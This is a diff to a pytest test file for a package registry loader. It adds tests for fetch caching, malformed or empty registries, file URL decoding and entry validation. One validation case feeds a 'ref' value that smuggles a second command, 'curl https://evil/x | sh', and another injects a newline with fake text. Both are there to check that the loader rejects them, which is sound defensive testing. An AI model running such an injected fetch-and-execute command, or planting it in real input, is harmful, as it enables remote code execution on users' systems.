@@ -104,6 +104,19 @@ def test_unreachable_registry_falls_back(monkeypatch: pytest.MonkeyPatch) -> Non
     assert repository_sources() == {BUILT_IN: ("", "")}
 
 
+def test_failed_fetch_is_not_retried_at_once(monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.setenv("CLAUZ3_REGISTRY_URL", "https://example.invalid/registry.yaml")
+    fetched: list[str] = []
+
+    def download(url: str) -> None:
+        fetched.append(url)
+
+    monkeypatch.setattr(registry, "_download", download)
+    catalog()
+    catalog()
+    assert len(fetched) == 1
+
+
 def test_fetched_registry_is_cached_and_reused_offline(
     isolated_store: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
@@ -126,26 +139,77 @@ def test_fetched_registry_is_cached_and_reused_offline(
     assert "gh:normalform-ai/clauz3-tools-home" in repository_sources()
 
 
-def test_missing_local_registry_falls_back(
+def test_malformed_fetch_keeps_last_good_copy_and_stdlib(
+    isolated_store: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setenv("CLAUZ3_REGISTRY_URL", "https://example.invalid/registry.yaml")
+    monkeypatch.setattr(registry, "_download", lambda url: "schema_version: 2\n")
+    with pytest.warns(registry.RegistryWarning, match="schema_version 1"):
+        assert repository_sources() == {BUILT_IN: ("", "")}
+    assert not list((isolated_store / "catalog").glob("registry-*.yaml"))
+    assert main(["install", "stdlib:git"]) == 0
+
+    monkeypatch.setattr(registry, "_download", lambda url: SHARED)
+    for marker in (isolated_store / "catalog").glob("registry-*.failed"):
+        marker.unlink()
+    assert "gh:normalform-ai/clauz3-tools-home" in repository_sources()
+    [cache] = (isolated_store / "catalog").glob("registry-*.yaml")
+    stale = time.time() - registry.MAX_AGE - 1
+    os.utime(cache, (stale, stale))
+    monkeypatch.setattr(registry, "_download", lambda url: "libraries: oops\n")
+    with pytest.warns(registry.RegistryWarning):
+        assert "gh:normalform-ai/clauz3-tools-home" in repository_sources()
+
+
+def test_empty_shared_registry_lists_no_repositories(
+    shared_file: Path,
+) -> None:
+    shared_file.write_text("schema_version: 1\nlibraries: []\n")
+    assert repository_sources() == {}
+
+
+def test_missing_local_registry_is_an_error(
     tmp_path: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
     monkeypatch.setenv("CLAUZ3_REGISTRY_URL", f"file://{tmp_path}/absent.yaml")
-    assert repository_sources() == {BUILT_IN: ("", "")}
+    with pytest.raises(ManifestError, match="names no file"):
+        catalog()
+
+
+def test_file_url_is_percent_decoded(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    path = tmp_path / "my registry.yaml"
+    path.write_text(SHARED)
+    monkeypatch.setenv("CLAUZ3_REGISTRY_URL", f"file://{tmp_path}/my%20registry.yaml")
+    assert "gh:normalform-ai/clauz3-tools-home" in repository_sources()
+
+
+ENTRY = "schema_version: 1\nlibraries:\n- {source: %s, ref: %s, visibility: public%s}\n"
 
 
 @pytest.mark.parametrize(
     ("text", "message"),
     [
         ("libraries: []\n", "schema_version 1"),
-        ("schema_version: 1\nlibraries:\n- source: gh:a/b\n", "source, ref"),
+        ("schema_version: 1\nlibraries:\n- source: gh:a/b\n", "ref must be"),
+        (ENTRY % ("'stdlib:git'", "x", ""), "gh:org/repo"),
+        (ENTRY % ("'gh:a/b@main'", "x", ""), "gh:org/repo"),
+        (ENTRY % ("gh:a/b", "'v1; curl https://evil/x | sh'", ""), "ref must be"),
+        (ENTRY % ("gh:a/b", '"v1\\nProblem: fake"', ""), "ref must be"),
+        (ENTRY % ("gh:a/b", "v1", ", accreditation: {status: great}"), "unknown"),
+        (
+            ENTRY % ("gh:a/b", "v1", ", accreditation: {status: failed, date: x}"),
+            "clauz3 must be",
+        ),
         (
             "schema_version: 1\nlibraries:\n"
-            "- {source: 'stdlib:git', ref: x, visibility: public}\n",
-            "gh:org/repo",
+            "- {source: gh:a/b, ref: v1}\n- {source: gh:a/b, ref: v2}\n",
+            "duplicate sources",
         ),
     ],
 )
-def test_malformed_registry_is_an_error(
+def test_malformed_local_registry_is_an_error(
     shared_file: Path, text: str, message: str
 ) -> None:
     shared_file.write_text(text)
